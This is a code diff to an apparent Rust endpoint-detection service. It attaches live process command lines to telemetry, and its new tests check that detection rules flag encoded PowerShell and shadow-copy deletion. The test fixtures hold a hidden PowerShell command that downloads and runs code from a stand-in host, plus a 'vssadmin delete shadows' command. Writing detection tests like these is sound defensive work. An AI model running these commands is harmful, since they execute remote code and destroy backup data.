@@ -7,6 +7,7 @@
 //! covered by Linux unit tests.
 
 use crate::baseline::{BaselinePruneReport, WalCheckpointReport};
+use crate::command_line::CommandLineCache;
 use crate::ipc::start_ipc_server_with_shutdown;
 use crate::runtime::{runtime_vault_root, ServiceRuntime, SharedRuntime};
 use crate::{
@@ -385,6 +386,7 @@ pub async fn run_event_loop_with_maintenance(
 ) -> Result<RuntimeHealthSnapshot> {
     let config = config.sanitized();
     let mut health = RuntimeHealthSnapshot::default();
+    let mut command_lines = CommandLineCache::new();
     let mut baseline_tick = maintenance_ticker(config.baseline_interval);
     let mut tree_tick = maintenance_ticker(config.process_tree_interval);
 
@@ -396,10 +398,10 @@ pub async fn run_event_loop_with_maintenance(
                 break;
             }
             event = rx.recv() => {
-                let Some(event) = event else {
+                let Some(mut event) = event else {
                     break;
                 };
-                match process_one_event(&runtime, &tree, &event) {
+                match process_one_event(&runtime, &tree, &mut event, &mut command_lines) {
                     Ok(EventResult::OwnershipRejected) => {
                         health.ownership_rejected = health.ownership_rejected.saturating_add(1);
                     }
@@ -538,7 +540,8 @@ enum EventResult {
 fn process_one_event(
     runtime: &SharedRuntime,
     tree: &SharedProcessTreeGraph,
-    event: &TelemetryEvent,
+    event: &mut TelemetryEvent,
+    command_lines: &mut CommandLineCache,
 ) -> Result<EventResult> {
     // The worker can advance the tree while telemetry waits in the queue.
     // Missing context must not be interpreted as zero mutations.
@@ -558,12 +561,19 @@ fn process_one_event(
         let exited = node.stopped_at.is_some();
         Some((
             exited,
+            node.started_at,
             graph.guardrail_context(process.pid, process.ppid, at),
         ))
     });
-    let Some((exited, (parent_image_name, mutation_count_3s, avg_entropy_3s))) = context else {
+    let Some((exited, started_at, (parent_image_name, mutation_count_3s, avg_entropy_3s))) =
+        context
+    else {
         return Ok(EventResult::OwnershipRejected);
     };
+    // Kernel-Process starts omit CommandLine. Attach a lifetime-pinned value
+    // before guardrails and Tier 1 so encoded PowerShell and vssadmin rules
+    // can see live arguments. Query failures stay empty.
+    command_lines.attach(event, started_at);
     let observation = PipelineObservation {
         parent_image_name,
         mutation_count_3s,
@@ -1280,6 +1290,155 @@ mod tests {
             assert!(guard.store.domain_seen("fresh.test").unwrap());
         }
         let _ = std::fs::remove_dir_all(vault);
+    }
+
+    const ENCODED_PS: &str = "powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AZQB4AGEAbQBwAGwAZQAuAHQAZQBzAHQALwBhACcAKQA=";
+
+    struct ResetCommandLine(u32);
+    impl Drop for ResetCommandLine {
+        fn drop(&mut self) {
+            crate::command_line::set_test_command_line(self.0, None);
+        }
+    }
+
+    fn start_without_command_line(
+        pid: u32,
+        name: &str,
+        path: &str,
+        at: DateTime<Utc>,
+    ) -> TelemetryEvent {
+        TelemetryEvent {
+            event_id: Uuid::new_v4(),
+            timestamp_utc: at,
+            event_type: EventType::ProcessStart,
+            process: ProcessInfo {
+                pid,
+                ppid: 1000,
+                image_name: name.into(),
+                image_path: path.into(),
+                command_line: None,
+                sha256: None,
+                is_signed: true,
+                signer_name: Some("Microsoft Windows".into()),
+                integrity_level: Some(IntegrityLevel::Medium),
+                lineage: vec!["explorer.exe".into(), name.into()],
+            },
+            metrics_window_60s: None,
+            network_detail: None,
+            script_detail: None,
+        }
+    }
+
+    async fn score_start(
+        event: TelemetryEvent,
+        wait_for_rule: Option<&str>,
+    ) -> Vec<common::ipc::AlertRecord> {
+        let vault = std::env::temp_dir().join(format!("403-cmdline-{}", Uuid::new_v4().simple()));
+        let runtime = ServiceRuntime::open_in_memory(&vault).unwrap();
+        runtime
+            .store
+            .ensure_learning_mode_started(Utc::now())
+            .unwrap();
+        let runtime: SharedRuntime = Arc::new(Mutex::new(runtime));
+        let tree = Arc::new(SharedProcessTreeGraph::new());
+        tree.with_graph_mut(|graph| {
+            graph.record_process_start(
+                event.process.pid,
+                event.process.ppid,
+                event.process.image_name.clone(),
+                event.process.image_path.clone(),
+                None,
+                event.timestamp_utc,
+            )
+        });
+        let (tx, rx) = mpsc::channel(4);
+        let signal = ShutdownSignal::new();
+        let waiter = signal.subscribe();
+        let loop_runtime = Arc::clone(&runtime);
+        let handle =
+            tokio::spawn(async move { run_event_loop(loop_runtime, tree, rx, waiter).await });
+        tx.send(event).await.unwrap();
+        if let Some(rule) = wait_for_rule {
+            let deadline = tokio::time::Instant::now() + std::time::Duration::from_secs(2);
+            loop {
+                let alerts = runtime.lock().unwrap().store.list_alerts(8).unwrap();
+                if alerts.iter().any(|alert| alert.rule_id == rule)
+                    || tokio::time::Instant::now() >= deadline
+                {
+                    break;
+                }
+                tokio::time::sleep(std::time::Duration::from_millis(10)).await;
+            }
+        } else {
+            tokio::time::sleep(std::time::Duration::from_millis(80)).await;
+        }
+        signal.trigger();
+        handle.await.unwrap().unwrap();
+        let alerts = runtime.lock().unwrap().store.list_alerts(8).unwrap();
+        let _ = std::fs::remove_dir_all(vault);
+        alerts
+    }
+
+    #[tokio::test]
+    async fn injected_encoded_powershell_start_trips_guardrail() {
+        let pid = 92001;
+        let _reset = ResetCommandLine(pid);
+        crate::command_line::set_test_command_line(pid, Some(ENCODED_PS));
+        let event = start_without_command_line(
+            pid,
+            "powershell.exe",
+            r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            Utc::now(),
+        );
+        let alerts = score_start(event, Some("encoded_powershell_entropy")).await;
+        assert!(
+            alerts
+                .iter()
+                .any(|alert| alert.rule_id == "encoded_powershell_entropy"),
+            "live start without a Kernel-Process command line must still score encoded PowerShell: {alerts:?}"
+        );
+    }
+
+    #[tokio::test]
+    async fn injected_vssadmin_start_trips_credential_access() {
+        let pid = 92002;
+        let _reset = ResetCommandLine(pid);
+        crate::command_line::set_test_command_line(
+            pid,
+            Some("vssadmin.exe delete shadows /all /quiet"),
+        );
+        let event = start_without_command_line(
+            pid,
+            "vssadmin.exe",
+            r"C:\Windows\System32\vssadmin.exe",
+            Utc::now(),
+        );
+        let alerts = score_start(event, Some("credential_access")).await;
+        assert!(
+            alerts
+                .iter()
+                .any(|alert| alert.rule_id == "credential_access"),
+            "vssadmin delete shadows must be visible once the live command line is attached: {alerts:?}"
+        );
+    }
+
+    #[tokio::test]
+    async fn missing_command_line_does_not_invent_encoded_powershell() {
+        let pid = 92003;
+        let _reset = ResetCommandLine(pid);
+        let event = start_without_command_line(
+            pid,
+            "powershell.exe",
+            r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            Utc::now() - chrono::Duration::seconds(1),
+        );
+        let alerts = score_start(event, None).await;
+        assert!(
+            alerts
+                .iter()
+                .all(|alert| alert.rule_id != "encoded_powershell_entropy"),
+            "a failed command-line query must not fabricate encoded PowerShell: {alerts:?}"
+        );
     }
 
     fn sample_event() -> TelemetryEvent {
